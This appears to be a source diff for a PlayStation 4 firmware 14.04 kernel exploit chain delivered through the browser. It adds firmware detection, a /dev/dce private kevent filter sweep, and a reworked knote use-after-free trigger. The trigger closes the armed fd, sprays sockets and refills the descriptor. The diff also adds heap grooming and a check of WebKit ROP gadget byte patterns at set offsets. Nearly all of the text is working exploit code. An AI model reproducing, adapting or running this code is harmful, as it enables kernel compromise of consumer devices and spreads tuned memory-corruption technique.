@@ -27,8 +27,17 @@ const K_1404 = {
 let _is1404 = false;
 let _kqDevice = null;   
 let _kqFilter = 0xFFFF;  // EVFILT_READ; 0xFFFE = EVFILT_WRITE
-let _routeCfg = "auto";  // auto | dev | pipe
+let _kqFilterLocked = false;  // true when the URL pinned filt=...
+let _routeCfg = "auto";  // auto | dev | dce | pipe
 let _forceDev = null;    // explicit /dev/x override from ?dev=
+
+// 14.04 door, per PhantomNET [DAOG]: /dev/dce.  The dce cdev registers private
+// kevent filters; a sweep of -12..-47 on 14.04 accepts -16,-17,-19,-20,-21,
+// -22,-23 (note: -18 is NOT in the accepted set on 14.04).  Default to -17,
+// rotate through the rest on each attempt so a run sweeps them.
+const DCE_PATH = "/dev/dce";
+const DCE_FILTERS = [-17, -16, -19, -20, -21, -22, -23];
+let _dceFilterIdx = 0;
 
 const GADGETS = {
   pivot:  [0x0d2812, "488b67385fc3"],
@@ -139,6 +148,28 @@ function cfg(name, dflt) {
     const got = p && p.get(name);
     return (got === null || got === undefined || got === "") ? dflt : got;
   } catch (e) { return dflt; }
+}
+
+// Firmware selection.  The media-player / MKV delivery path does not always
+// report the firmware in navigator.userAgent, and this tree only carries the
+// 14.04 kernel table, so the UA is a hint rather than a gate:
+//   ?fw=14.04 / ?fw=1404  -> force 14.04 (recommended for the media path)
+//   ?fw=14.02 / ?fw=1402  -> force the legacy 14.02 table
+//   no param, PS4 UA      -> use the UA version
+//   no param, no PS4 UA   -> 14.04, because DM14.04 is the target build
+function detectFw() {
+  let raw = String(cfg("fw", cfg("fwv", cfg("firmware", "")))).toLowerCase();
+  raw = raw.replace(/_/g, ".").replace(/^ps4[\/ .-]*/, "");
+  if (raw === "1404" || raw === "14.04") return "14.04";
+  if (raw === "1402" || raw === "14.02") return "14.02";
+
+  const ua = (typeof navigator !== "undefined" && navigator.userAgent) || "";
+  const m = ua.match(/PlayStation\s+4[\/ ](\d+)\.(\d+)/);
+  if (m) {
+    const minor = parseInt(m[2], 10);
+    return m[1] + "." + String(isNaN(minor) ? m[2] : minor).padStart(2, "0");
+  }
+  return "14.04";
 }
 
 const LOW = 0x100000000;
@@ -326,7 +357,7 @@ function shooter(gad) {
     g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
     sockaddr: alloc(16),
   };
-  const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1];
+  const bs = [16, 2, 0, 0, 0x7f, 0, 0, 1];
   for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i];
 
   s.hold = function (path) {
@@ -345,39 +376,41 @@ function shooter(gad) {
     this.fired++;
 
     
-    const useDevice = !!_kqDevice;
+    let useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
+    let refillFds = [];
     let pipeR = -1, pipeW = -1;
 
     if (useDevice) {
-      
+      // DEVICE PATH (upstream afterglow shape): open the node ONCE, arm the
+      // private filter on that fd, then close THE SAME fd after the spray is
+      // prepared. Closing a second, different open never detaches the knote
+      // (kn_kevent.ident != closed fd), which is exactly why every earlier
+      // two-fd dce attempt armed rv=0 and then missed.
       say("    [take] device path: " + _kqDevice);
-      // Two-fd trick: arm the knote on `watched`, then close a SECOND open of
-      // the same node (`doomed`) so the shared softc is freed while the knote
-      // still points at it. Requires a device whose close() frees the object
-      // the knote references (per-fd cdevpriv defeats this, as on 14.04 dipsw).
-      let wfd = sc(S.open, cstr(_kqDevice).at, 0).i32;
-      if (wfd < 0) wfd = sc(S.open, cstr(_kqDevice).at, 2).i32;
-      if (wfd < 0) {
-        this.why = "device open failed: " + _kqDevice + " errno=" + host().errno();
-        return null;
+      const m0 = (_kqDevice === DCE_PATH) ? 2 : 0;
+      const m1 = m0 === 2 ? 0 : 2;
+      let devFd = sc(S.open, cstr(_kqDevice).at, m0).i32;
+      if (devFd < 0) devFd = sc(S.open, cstr(_kqDevice).at, m1).i32;
+      if (devFd < 0) {
+        say("    [take] " + _kqDevice + " refused errno=" + host().errno()
+            + " -- falling back to pipe read end");
+        useDevice = false;
+      } else {
+        say("    [take] step 1: device fd=" + devFd
+            + " (single open; this exact fd is closed at the spray)");
+        watched = devFd;
+        doomed = devFd;
+        // NO extra dup of the device here. A donor keeps f_count > 1, so
+        // close() never runs fo_close and the softc we need freed stays alive.
+        // The fd NUMBER is refilled after the spray with dup(kqueue).
+        // deliberately not pushed to this.devs: the close below is the only one
       }
-      let dfd = sc(S.open, cstr(_kqDevice).at, 0).i32;
-      if (dfd < 0) dfd = sc(S.open, cstr(_kqDevice).at, 2).i32;
-      if (dfd < 0) {
-        this.why = "second open of " + _kqDevice + " failed errno=" + host().errno();
-        sc(S.close, wfd);
-        return null;
-      }
-      say("    [take] step 1: watched fd=" + wfd + " doomed fd=" + dfd);
-      this.devs.push(wfd);
-      watched = wfd;
-      doomed = dfd;
+    }
+    if (!useDevice) {
       
-    } else {
-      
-      say("    [take] pipe fallback (no kqfilter device found)");
+      say("    [take] pipe route: pipe -> dup -> kqueue (EVFILT_READ)");
       say("    [take] step 1: pipe() ...");
       const pipeBuf = alloc(8);
       const pipeRv = sc(S.pipe, pipeBuf.at).i32;
@@ -391,14 +424,19 @@ function shooter(gad) {
       this.devs.push(pipeR);
       this.devs.push(pipeW);
 
-      say("    [take] step 2: dup read-end for doomed ...");
-      doomed = sc(S.dup, pipeR).i32;
-      say("    [take] step 2: doomed fd=" + doomed);
-      if (doomed < 0) {
+      // Verified 14.04 sequence (kern_exploit_sc.py build_full_shellcode, the
+      // one that runs): watched = dup(read end); arm the knote on the DUP;
+      // keep the ORIGINAL read end open because the seed/spare dup pressure
+      // duplicates it; close the dup to drop the knote; spray; re-arm.
+      say("    [take] step 2: dup read-end (the armed fd, closed at the spray) ...");
+      watched = sc(S.dup, pipeR).i32;
+      say("    [take] step 2: watched fd=" + watched + "  original read=" + pipeR
+          + " stays open for dup pressure");
+      if (watched < 0) {
         this.why = "dup failed errno=" + host().errno();
         return null;
       }
-      watched = doomed;
+      this.devs.push(watched);
     }
 
     say("    [take] step 3: kqueue ...");
@@ -410,17 +448,27 @@ function shooter(gad) {
     }
     this.queues.push(q);
     const ev = alloc(32);
-    const arm = function () {
+    // Pipe read end uses EVFILT_READ in the verified 14.04 sequence; the dce
+    // door uses its private filter id. The legacy builder in the media pack
+    // used EVFILT_TIMER + EV_DELETE, but that variant is NOT the one that
+    // runs there (build_full_shellcode is).
+    const armFilter = useDevice ? _kqFilter : 0xFFFF;
+    const arm = function (flags, filt) {
+      const useFilt = (filt === undefined) ? armFilter : filt;
       ev.dv.setUint32(0, watched >>> 0, true);
       ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, _kqFilter & 0xFFFF, true);
-      ev.dv.setUint16(10, 0x0001, true);
+      ev.dv.setUint16(8, useFilt & 0xFFFF, true);
+      ev.dv.setUint16(10, (flags === undefined ? 0x0001 : flags) & 0xFFFF, true);
       ev.dv.setUint32(12, 0, true);
       ev.u8.fill(0, 16, 32);
       return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     };
-    say("    [take] step 4: kevent arm ...");
-    const armed = arm();
+    say("    [take] step 4: kevent arm ("
+        + (useDevice
+            ? ("dce filt=" + ((armFilter & 0x8000) ? (armFilter - 0x10000) : armFilter))
+            : "pipe EVFILT_READ")
+        + ") ...");
+    const armed = arm(0x0001);
     say("    [take] step 4: armed rv=" + armed);
     if (armed !== 0) {
       this.why = "kevent would not arm, rv=" + armed
@@ -452,12 +500,18 @@ function shooter(gad) {
     req.dv.setUint32(32, TUNE.object, true);
 
     
+    // Dups used purely as heap/fd pressure for this one trigger.  They are
+    // closed again right after the second arm() (see below); keeping them open
+    // would cost ~112 fds per take() and attempt() can fire several takes and
+    // retry in the same page (runAfterglow loops up to 8 times).
+    const groomed = [];
     if (!useDevice) {
       const want = TUNE.seed;
       for (let i = 0; i < want; i++) {
         const d = sc(S.dup, pipeR).i32;
         if (d < 0) break;
         this.devs.push(d);
+        groomed.push(d);
         STATE.clones++;
       }
     }
@@ -497,7 +551,14 @@ function shooter(gad) {
     }
 
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    sc(S.close, doomed);
+    // Drop the armed fd. Device route: close the second open (`doomed`).
+    // Pipe route: close the dup the knote sits on; the original read end stays
+    // open so the pipe object survives and the dup pressure below still works.
+    const closedFd = useDevice ? doomed : watched;
+    say("    [take] step 5: close(" + closedFd + ") "
+        + (useDevice ? "-- shared softc free" : "-- armed dup, knote left dangling"));
+    sc(S.close, closedFd);
+    this.devs = this.devs.filter(function (fd) { return fd !== closedFd; });
     if (batch) {
       for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
     } else {
@@ -510,17 +571,49 @@ function shooter(gad) {
       // spare dups already done pre-spray (seed block above); add post-spray top-up
       for (let i = 0; i < TUNE.spare; i++) {
         const d = sc(S.dup, pipeR).i32;
-        if (d >= 0) this.devs.push(d);
+        if (d >= 0) { this.devs.push(d); groomed.push(d); }
       }
     } else {
-      // device route: fresh opens drop real pointers into a still-empty hole,
-      // so the second arm() is merely useless instead of fatal.
-      for (let i = 0; i < TUNE.spare; i++) this.hold(_kqDevice);
+      // Re-fill the fd NUMBER the knote was armed on BEFORE the second kevent.
+      // The filler must NOT be another /dev/dce open: that would allocate a new
+      // softc and can re-attach the knote to it. dup(kqueue) is any valid file,
+      // which is all fget() needs for the ident lookup; the knote is matched by
+      // (ident, filter) in the queue, not by the file behind the number.
+      const got = [], tmp = [];
+      for (let i = 0; i < TUNE.spare; i++) {
+        const fd = sc(S.dup, q).i32;
+        if (fd < 0) continue;
+        tmp.push(fd);
+        if (got.length < 8) got.push(fd);
+      }
+      say("    [take] filler dups: " + (got.length ? got.join(",") : "none")
+          + " via dup(" + q + ") (watched was " + watched + ")");
+      refillFds = tmp;
     }
 
     this.sprayed = socks.length;
-    const r = arm();
+    // Second arm processes the stale knote (ident = the closed fd). Verified
+    // sequence re-arms with EV_ADD, same event as the first arm.
+    say("    [take] step 6: kevent trigger (EV_ADD filt="
+        + ((armFilter & 0x8000) ? (armFilter - 0x10000) : armFilter)
+        + " ident=" + watched + ") ...");
+    const r = arm(0x0001);
+    // Drop the filler dups again: after this call the window is already filled
+    // (or the plant failed), and leaving ~32 fds per attempt around starves the
+    // later attempts of low fd numbers.
+    for (let i = 0; i < refillFds.length; i++) sc(S.close, refillFds[i]);
+    refillFds = [];
+    say("    [take] step 6: trigger rv=" + r + "  " + (r === -1 ? "(EBADF/processed)" : "(fd still valid?)"));
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+    if (groomed.length) {
+      // The knote UAF has already fired (or already missed) at this point, so
+      // the dup pressure is inert.  Release it now and drop the fds from the
+      // teardown list so they are not closed twice.  pipeR/pipeW stay open:
+      // teardown() finds the real device table through them.
+      for (let i = 0; i < groomed.length; i++) sc(S.close, groomed[i]);
+      this.devs = this.devs.filter(function (fd) { return groomed.indexOf(fd) < 0; });
+      say("    released " + groomed.length + " grooming dups (pipeR/pipeW/kqueue kept for teardown)");
+    }
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
         + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
     return r;
@@ -880,8 +973,13 @@ function teardown(k, kbase, ofs, devs, queues, room) {
 
 export function probeAfterglow(ctx) {
   STATE.ctx = ctx;
-  const out = { ok: false, reasons: [] };
+  const fw = detectFw();
+  _is1404 = fw === "14.04";
+  const ua = (typeof navigator !== "undefined" && navigator.userAgent) || "";
+  const out = { ok: false, reasons: [], fw: fw };
   const no = function (why) { out.reasons.push(why); };
+  say("[fw] " + fw + " (forced=" + (cfg("fw", "") ? "yes" : "no")
+      + ", ua=" + (ua || "none") + ")");
 
   const noStub = seedStubs();
   out.stubs = noStub.length ? ("missing " + noStub.join(",")) : "all resolved";
@@ -912,6 +1010,49 @@ export function probeAfterglow(ctx) {
   out.gadgets = missing ? ("missing " + missing) : "all present";
   if (missing) no("gadget " + missing + " is missing -- different libc build");
 
+  // ---- media-pack 14.02 WebKit gadget cross-check (read-only) ---------------
+  // ps4-mediaplayer-jailbreak-main/ps4_offsets_1402.js reports every WebKit ROP
+  // RVA exactly +0x4000 from the 13.5x table the 14.04 tree inherits, but its
+  // expm1 anchor is explicitly UNVERIFIED.  We never switch offsets from this
+  // block; we only report whether all of the shifted patterns are really there
+  // on this console, so a bad guess cannot break the run.
+  if (ctx && ctx.p && ctx.webkitBase && ctx.off) {
+    const wkAlt = [
+      ["POP_RDI_RET", "wk_POP_RDI_RET", [0x5f, 0xc3]],
+      ["POP_RSI_RET", "wk_POP_RSI_RET", [0x5e, 0xc3]],
+      ["POP_RDX_RET", "wk_POP_RDX_RET", [0x5a, 0xc3]],
+      ["POP_RCX_RET", "wk_POP_RCX_RET", [0x59, 0xc3]],
+      ["POP_R8_RET", "wk_POP_R8_RET", [null, 0x58, 0xc3]],
+      ["POP_R9_RET", "wk_POP_R9_RET", [null, 0x59, 0xc3]],
+      ["POP_RAX_RET", "wk_POP_RAX_RET", [0x58, 0xc3]],
+      ["LEAVE_RET", "wk_LEAVE_RET", [0xc9, 0xc3]],
+      ["MOV_RDI_RAX_RET", "wk_MOV_QWORD_PTR_RDI_RAX_RET", [0x48, 0x89, 0x07, 0xc3]],
+      ["G0", "wk_MOV_RDI_RSI_30_CALL", [0x48, 0x8b, 0x7e, 0x30]],
+      ["G1", "wk_POP_RAX_MOV_RAX_JMP_18", [0x58, 0x48, 0x8b, 0x07]],
+      ["G2", "wk_PUSH_RBP_MOV_RBP_RSP_10", [0x55, 0x48, 0x89, 0xe5]],
+      ["G3", "wk_MOV_RDI_RAX_8_CALL_20", [0x48, 0x8b, 0x78, 0x08]],
+      ["G4", "wk_MOV_RDX_RAX_18_CALL_10", [0x48, 0x8b, 0x50, ctx.off.pivot_view_sp]],
+      ["G5", "wk_PUSH_RDX_POP_RSP_RET", [0x52, 0x5c, 0xc3]],
+    ];
+    const miss = [];
+    let hit = 0;
+    for (let gi = 0; gi < wkAlt.length; gi++) {
+      const key = wkAlt[gi][1];
+      if (ctx.off[key] === undefined) { miss.push(wkAlt[gi][0] + "(nokey)"); continue; }
+      const a = ctx.webkitBase.add32(ctx.off[key] + 0x4000);
+      const pat = wkAlt[gi][2];
+      let good = true;
+      for (let i = 0; i < pat.length; i++) {
+        if (pat[i] === null) continue;
+        if (ctx.p.read1(a.add32(i)) !== pat[i]) { good = false; break; }
+      }
+      if (good) hit++; else miss.push(wkAlt[gi][0]);
+    }
+    out.wkAlt = hit + "/" + wkAlt.length;
+    say("[wk-alt] media 14.02 gadget set (+0x4000): " + hit + "/" + wkAlt.length
+        + (miss.length ? (" missing " + miss.slice(0, 8).join(",")) : " *** ALL MATCH ***"));
+  }
+
   let dirty = 0;
   for (let off = 0; off <= HOST.last - HOST.free - 4; off += 4) {
     if (rd4(plus(libc, HOST.free + off)) !== 0) dirty++;
@@ -920,12 +1061,75 @@ export function probeAfterglow(ctx) {
   if (dirty) no("the spare room behind libc is occupied");
 
   let node = null;
-  for (let i = 0; i < PROBE_NODES.length; i++) {
-    const fd = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
-    if (fd >= 0) { node = PROBE_NODES[i]; break; }
+  if (_is1404) {
+    // 14.04 door self-test: /dev/dce first, then the pipe read-end fallback.
+    // Read-only: every kqueue is closed (disarming its knote) before the fd is
+    // closed, so nothing is freed with a live knote and no kernel byte changes.
+    let dce = sc(S.open, cstr(DCE_PATH).at, 2).i32;
+    let dceMode = "rw";
+    if (dce < 0) { dce = sc(S.open, cstr(DCE_PATH).at, 0).i32; dceMode = "ro"; }
+    const hits = [];
+    if (dce >= 0) {
+      for (let i = 0; i < DCE_FILTERS.length; i++) {
+        const f = DCE_FILTERS[i];
+        const q = sc(S.kqueue).i32;
+        if (q < 0) break;
+        const ev = alloc(32);
+        wipe(ev, 32);
+        ev.dv.setUint32(0, dce >>> 0, true);
+        ev.dv.setInt16(8, f, true);
+        ev.dv.setUint16(10, 0x0001, true);   // EV_ADD
+        const rv = sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
+        if (rv === 0) hits.push(f);
+        sc(S.close, q);                       // disarm before dce close
+      }
+      sc(S.close, dce);
+    }
+    say("[probe] 14.04 dce door: open="
+        + (dce >= 0 ? ("fd " + dce + " " + dceMode) : ("fail e" + host().errno()))
+        + " accepted=[" + hits.join(",") + "]");
+    out.dceRoute = "dce=" + dce + " accepted=" + hits.join(",");
+    if (hits.length) node = DCE_PATH;
+    else no("/dev/dce refused the private filter set " + DCE_FILTERS.join(","));
+
+    const pb = alloc(8);
+    const rvPipe = sc(S.pipe, pb.at).i32;
+    let pr = -1, pw = -1, dupFd = -1, qfd = -1, armRv = null;
+    if (rvPipe === 0) {
+      pr = pb.dv.getInt32(0, true);
+      pw = pb.dv.getInt32(4, true);
+      dupFd = sc(S.dup, pr).i32;
+      qfd = sc(S.kqueue).i32;
+      if (dupFd >= 0 && qfd >= 0) {
+        const ev = alloc(32);
+        wipe(ev, 32);
+        ev.dv.setUint32(0, dupFd >>> 0, true);
+        ev.dv.setUint16(8, 0xFFFF, true);
+        ev.dv.setUint16(10, 0x0001, true);
+        armRv = sc(S.kevent, qfd, ev.at, 1, 0, 0, 0).i32;
+      }
+    }
+    say("[probe] 14.04 pipe fallback: pipe=" + (rvPipe === 0 ? "ok" : ("fail e" + host().errno()))
+        + " read=" + pr + " dup=" + (dupFd >= 0 ? ("fd " + dupFd) : "fail")
+        + " kqueue=" + (qfd >= 0 ? ("fd " + qfd) : "fail")
+        + " arm=" + (armRv === null ? "n/a" : armRv));
+    out.pipeRoute = "pipe=" + rvPipe + " read=" + pr + " dup=" + dupFd
+        + " kqueue=" + qfd + " arm=" + armRv;
+    if (!node && rvPipe === 0 && dupFd >= 0 && qfd >= 0 && armRv === 0)
+      node = "pipe(read)";
+    if (!node && rvPipe !== 0) no("pipe(2) also refused, errno " + host().errno());
+    if (qfd >= 0) sc(S.close, qfd);
+    if (dupFd >= 0) sc(S.close, dupFd);
+    if (pr >= 0) sc(S.close, pr);
+    if (pw >= 0) sc(S.close, pw);
+  } else {
+    for (let i = 0; i < PROBE_NODES.length; i++) {
+      const fd = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
+      if (fd >= 0) { node = PROBE_NODES[i]; break; }
+    }
   }
   out.probeNode = node;
-  if (!node) no("no usable device node for the probe descriptor");
+  if (!node) no("no usable descriptor for the probe fd");
 
   const held = [];
   if (!_is1404) {
@@ -939,8 +1143,8 @@ export function probeAfterglow(ctx) {
     if (!held.length) no("/dev/dipsw cannot be opened in this sandbox");
   } else {
     
-    out.apm = "skipped (14.04 pipe-based path)";
-    say("[probe] 14.04: skipping dipsw clone-hold check — pipe+dup UAF path");
+    out.apm = "skipped (14.04 dce door)";
+    say("[probe] 14.04: skipping dipsw clone-hold check — dce door + f_ops plant");
   }
 
   
@@ -954,12 +1158,24 @@ export function probeAfterglow(ctx) {
     }
     for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
   } else {
-    multiOpen = 4; 
+    // dce door: the reference opens /dev/dce per plant, so multi-open is useful
+    // to report but not required. Informational only.
+    for (let u = 0; u < 4; u++) {
+      const fd = sc(S.open, cstr(DCE_PATH).at, 2).i32;
+      if (fd >= 0) { multiOpen++; multiTemps.push(fd); }
+      else break;
+    }
+    for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
   }
   out.units = multiOpen;
-  out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
-  out.unitRefused = multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen);
-  if (multiOpen < 3) no("only " + multiOpen + " simultaneous dipsw opens (need 3+)");
+  if (_is1404) {
+    out.unitList = multiOpen + "x " + DCE_PATH + " multi-open";
+    out.unitRefused = "-";
+  } else {
+    out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
+    out.unitRefused = multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen);
+    if (multiOpen < 3) no("only " + multiOpen + " simultaneous dipsw opens (need 3+)");
+  }
 
   const pin = pinCore();
   out.pin = pin.ok ? ("core " + pin.core + " of [" + pin.allowed + "]") : ("FAILED: " + pin.note);
@@ -1022,7 +1238,8 @@ export function probeAfterglow(ctx) {
   say("probe pin    " + out.pin);
   say("probe window " + out.window);
   say("probe UDP    " + out.udp + " of " + TUNE.sprays + " needed");
-  say("probe SHOTS  " + out.units + " units, a run needs 3");
+  say("probe SHOTS  " + out.units + (out.fw === "14.04" ? " units (dce multi-open, informational)"
+      : " units, a run needs 3"));
   if (out.ok) say("probe VERDICT usable");
   else for (let i = 0; i < out.reasons.length; i++) say("probe BLOCKED " + out.reasons[i]);
   return out;
@@ -1036,7 +1253,7 @@ export function routeLab(ctx) {
   STATE.ctx = ctx;
   const pad = function (s, n) { s = String(s); while (s.length < n) s += " "; return s; };
   const ua = navigator.userAgent || "";
-  const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
+  const is1404 = detectFw() === "14.04";
 
   say("=== ROUTE LAB (afterglow) ===");
   say("[lab] fw=" + (is1404 ? "14.04" : (ua.match(/PlayStation\s+4[\/ ](\d+\.\d+)/) || ["", "unknown"])[1])
@@ -1129,6 +1346,14 @@ export function routeLab(ctx) {
     }
     const rd = kqArm(o.fd, 0xFFFF);
     const wr = kqArm(o.fd, 0xFFFE);
+    // 14.04 private filters: the dce cdev registers these, and EVFILT_READ /
+    // EVFILT_WRITE usually fail on it. Sweep the accepted set read-only.
+    const priv = [];
+    if (is1404) {
+      for (let m = 0; m < DCE_FILTERS.length; m++) {
+        if (kqArm(o.fd, DCE_FILTERS[m] & 0xFFFF).rv === 0) priv.push(DCE_FILTERS[m]);
+      }
+    }
     const extras = [];
     for (let m = 0; m < 3; m++) {
       const e = openDev(path);
@@ -1138,12 +1363,13 @@ export function routeLab(ctx) {
     for (let m = 0; m < extras.length; m++) sc(S.close, extras[m]);
     sc(S.close, o.fd);
 
-    const rec = { path: path, mode: o.mode, rd: rd.rv, wr: wr.rv, multi: multi };
+    const rec = { path: path, mode: o.mode, rd: rd.rv, wr: wr.rv, priv: priv, multi: multi };
     results.push(rec);
-    const hit = (rd.rv === 0 || wr.rv === 0) && multi >= 2;
+    const hit = (rd.rv === 0 || wr.rv === 0 || priv.length > 0) && multi >= 2;
     say("[lab] " + pad(path, 26)
         + "RD=" + (rd.rv === 0 ? "OK" : "no") + "(" + rd.rv + ")"
         + " WR=" + (wr.rv === 0 ? "OK" : "no") + "(" + wr.rv + ")"
+        + (is1404 ? (" priv=[" + priv.join(",") + "]") : "")
         + " multi=" + multi + " " + o.mode
         + (hit ? "  *** CANDIDATE ***" : ""));
   }
@@ -1151,11 +1377,21 @@ export function routeLab(ctx) {
   const cands = [];
   for (let i = 0; i < results.length; i++) {
     const r = results[i];
-    if ((r.rd === 0 || r.wr === 0) && r.multi >= 2) cands.push(r);
+    if ((r.rd === 0 || r.wr === 0 || (r.priv && r.priv.length > 0)) && r.multi >= 2) cands.push(r);
   }
 
   say("=== LAB SUMMARY ===");
-  if (!cands.length) {
+  if (is1404) {
+    const dce = results.filter(function (r) { return r.path === DCE_PATH; })[0];
+    if (dce && dce.priv && dce.priv.length) {
+      say("[lab] " + DCE_PATH + " accepts private filters [" + dce.priv.join(",") + "]");
+      say("[lab] 14.04 run -> ?afterglow=run&fw=14.04&filt=" + dce.priv[0]
+          + "   (default -17 rotates the set)");
+    } else {
+      say("[lab] " + DCE_PATH + " did not accept any of " + DCE_FILTERS.join(","));
+      say("[lab] 14.04 fallback -> ?afterglow=run&fw=14.04&route=pipe");
+    }
+  } else if (!cands.length) {
     say("[lab] no kqueue + multi-open device found on this firmware.");
     say("[lab] fall back with  ?afterglow=run&route=pipe  (or share this table).");
   } else {
@@ -1181,122 +1417,186 @@ export function routeLab(ctx) {
 // It writes no kernel byte and patches no text.
 export function dceProbe(ctx) {
   STATE.ctx = ctx;
-  const out = { ok: false, dce: -1, hits: [], tested: 0, rows: [], tag: {} };
-  const missing = seedStubs();
+  const out = { ok: false, dce: -1, tag: {}, hits: [] };
+  const rep = function (tag, detail) {
+    try { host().mark(tag, detail == null ? "" : String(detail)); } catch (e) {}
+  };
+
+  // Seed only the syscalls this probe calls. The shared S table also lists
+  // pipe2/dynlib/etc. that this firmware may not expose as simple stubs, and
+  // requiring all of them used to abort the whole probe before it ran.
+  const seedNeed = function (nums) {
+    const c = host();
+    const need = new Set();
+    for (let i = 0; i < nums.length; i++) {
+      const n = nums[i];
+      if (!(c.stubAddr && c.stubAddr.has(n)) && !STATE.stubs[n]) need.add(n);
+    }
+    if (!need.size) return [];
+    const base = c.libkernelBase;
+    if (!base) return Array.from(need);
+    const limit = (c.off && c.off.k_scan_stage1) || 0x200000;
+    for (let o = 0; o < limit && need.size; o += 16) {
+      const q = c.p.read8(base.add32(o));
+      if ((q.low & 0x00ffffff) !== 0xc0c748 || (q.hi >>> 24) !== 0x49) continue;
+      const n = ((q.low >>> 24) | ((q.hi & 0x00ffffff) << 8)) >>> 0;
+      if (!need.has(n)) continue;
+      STATE.stubs[n] = base.add32(o);
+      need.delete(n);
+    }
+    return Array.from(need);
+  };
+
+  const missing = seedNeed([S.open, S.close, S.kqueue, S.kevent]);
   if (missing.length) {
-    say("[dce] no libkernel stub for syscall " + missing.join(",") + " -- cannot probe");
+    rep("KV-STUBS", "missing=" + missing.join(","));
     out.reason = "stubs";
     return out;
   }
+  rep("KV-BUILD", "dce-tag-probe v3");
 
-  // armOne(filt, lo, hi, data): fresh kqueue, one EV_ADD, close kqueue.
-  // ident is the full 64-bit (hi:lo) so we can pass a magic tag.
+  // Fresh kqueue, one EV_ADD, then close the kqueue. f_detach unlinks the knote
+  // from the dce softc knlist while the softc is still alive, so this is a
+  // read-only capability test: no softc is freed with a knote still linked.
   const armOne = function (filt, lo, hi, data) {
     const q = sc(S.kqueue).i32;
     if (q < 0) return { rv: -99, err: host().errno() };
     const ev = alloc(64);
     ev.u8.fill(0);
-    ev.dv.setUint32(0, lo >>> 0, true);    // ident low 32
-    ev.dv.setUint32(4, hi >>> 0, true);    // ident high 32
-    ev.dv.setInt16(8, filt, true);         // filter id
+    ev.dv.setUint32(0, lo >>> 0, true);    // ident[31:0]
+    ev.dv.setUint32(4, hi >>> 0, true);    // ident[63:32]
+    ev.dv.setInt16(8, filt, true);         // filter
     ev.dv.setUint16(10, 0x0001, true);     // EV_ADD
-    ev.dv.setUint32(16, data >>> 0, true); // data (same as the Hx plant)
+    ev.dv.setUint32(16, data >>> 0, true); // data
     const rv = sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     const err = host().errno();
-    sc(S.close, q);                        // close first: detach is symmetric
+    sc(S.close, q);
     return { rv: rv, err: err };
   };
 
-  // -13 attach (0x50e090): the "tagged ident" test is `ident & 0x0000f00000000000`,
-  // i.e. bits 44-47 (NOT 48-51). If that nibble is zero, ident is treated as an
-  // fd/pointer and acquire() runs (tag=ident>>48, chan=(ident>>40)&0xff). If the
-  // nibble is nonzero, ident>>48 is a magic tag: an accepted tag looks up the dce
-  // softc by pid and knlist_add()s the knote (EINVAL if no softc); an unaccepted
-  // tag returns 0 with no knlist_add. So set the marker nibble (<<44) AND the tag
-  // (<<48):
-  //   marker+tag51, no /dev/dce  -> -1 / 22   (tag path, softc miss)
-  //   marker+tag52               ->  0        (tag path, tag not in set) <- proves tag path
-  //   marker+tag51, /dev/dce open->  0        (tag path, softc found, knlist_add)
-  //   marker+tag07, /dev/dce open->  0        (second accepted tag set)
-  // A tag with no marker takes acquire() instead (control).
-  const MARK = 0x1000;                                          // bit 44 => bits 44-47 != 0
-  const TAG_LO = 0x00000000, TAG_HI = 0x00510000 | MARK;        // 0x00511000.., tag 0x51
-  const BAD_LO = 0x00000000, BAD_HI = 0x00520000 | MARK;        // 0x00521000.., tag 0x52 (invalid)
-  const TAG7_LO = 0x00000000, TAG7_HI = 0x00070000 | MARK;      // 0x00071000.., tag 0x07
-  const NOMARK_LO = 0x00000000, NOMARK_HI = 0x00510000;         // tag 0x51, no marker -> acquire
+  // attach tests ident & 0xf00000000000 (bits 44..47). Zero -> acquire path.
+  // Nonzero -> tag = ident >> 48 must be 0x51,0x58,0x59,0x60..0x63 or 0x06/0x07.
+  const MARK = 0x1000;                 // bit 44
+  const T51 = [0, 0x00510000 | MARK];  // marker + tag 0x51 (accepted)
+  const T52 = [0, 0x00520000 | MARK];  // marker + tag 0x52 (not accepted)
+  const T07 = [0, 0x00070000 | MARK];  // marker + tag 0x07 (accepted)
 
-  say("[dce] --- tag-ident branch (filter -13) ---");
-  let r = armOne(-13, TAG_LO, TAG_HI, 90);
-  out.tag.nodce = { rv: r.rv, err: r.err };
-  say("[dce] KV-TAG-NODCE filter -13 ident=0x0051+m rc=" + r.rv
-      + " e=" + r.err + "  (expect rc=-1 e=22: tag path, no softc)");
+  // ---- softc not open yet: an accepted tag must miss the empty priv list ----
+  let r = armOne(-13, T51[0], T51[1], 90);
+  out.tag.nodce = r;
+  rep("KV-TAG-NODCE", "rc=" + r.rv + " e=" + r.err + " want=-1/22");
 
-  r = armOne(-13, BAD_LO, BAD_HI, 90);
-  out.tag.badtag = { rv: r.rv, err: r.err };
-  say("[dce] KV-BADTAG   filter -13 ident=0x0052+m rc=" + r.rv
-      + " e=" + r.err + "  (expect rc=0: tag path, tag not in set)");
+  r = armOne(-13, T52[0], T52[1], 90);
+  out.tag.badtag = r;
+  rep("KV-BADTAG-NODCE", "rc=" + r.rv + " e=" + r.err + " want=0/0");
 
-  r = armOne(-13, NOMARK_LO, NOMARK_HI, 90);
